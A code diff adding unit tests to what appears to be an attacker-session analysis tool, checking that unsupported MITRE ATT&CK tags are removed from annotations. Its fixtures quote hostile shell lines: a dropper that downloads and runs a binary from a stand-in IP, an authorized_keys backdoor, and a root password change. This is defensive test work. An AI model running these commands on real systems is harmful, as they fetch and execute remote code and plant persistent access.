@@ -146,6 +146,38 @@ class DeterministicPostprocessingTests(unittest.TestCase):
             ["192.0.2.4", "c2.example.test"],
         )
 
+    @staticmethod
+    def _analysis(mitre):
+        return SessionAnalysis(
+            summary="Downloaded and ran a binary.",
+            intent="payload-deployment",
+            mitre_attack=mitre,
+            iocs=[],
+            severity="medium",
+            confidence="high",
+        )
+
+    def test_ungrounded_account_manipulation_is_dropped(self):
+        """#4253: a Mirai-style dropper has no account or key change, so T1098 goes."""
+        evidence = sanitize_text(
+            "cd /tmp; wget http://203.0.113.9/i; chmod 777 i; ./i; rm -f i", 4000
+        ).text
+        processed, flags = postprocess_annotation(
+            self._analysis(["T1098", "T1098.004", "T1105"]), evidence
+        )
+        self.assertEqual(processed.mitre_attack, ["T1105"])
+        self.assertIn("corrected_ungrounded_mitre", flags)
+
+    def test_grounded_account_manipulation_is_kept(self):
+        keys = sanitize_text("echo ssh-rsa AAA >> ~/.ssh/authorized_keys", 4000).text
+        processed, _ = postprocess_annotation(self._analysis(["T1098", "T1098.004"]), keys)
+        self.assertTrue({"T1098", "T1098.004"} <= set(processed.mitre_attack))
+        passwd = sanitize_text("echo root:x | chpasswd", 4000).text
+        processed, _ = postprocess_annotation(self._analysis(["T1098", "T1098.004"]), passwd)
+        self.assertIn("T1098", processed.mitre_attack)
+        # a credential change alone does not ground the key-specific child
+        self.assertNotIn("T1098.004", processed.mitre_attack)
+
     def test_url_stops_at_shell_metacharacters(self):
         """#4254: dropper shapes must not glue shell syntax onto the URL."""
         cases = {
